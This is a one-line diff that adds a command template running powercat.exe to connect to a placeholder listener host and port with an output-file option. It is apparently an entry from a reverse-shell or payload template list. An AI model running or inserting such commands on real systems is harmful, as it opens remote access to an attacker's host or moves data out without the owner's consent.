@@ -1,0 +1,1 @@
+powercat.exe -c ${lhost} -p ${port} -o ${file}
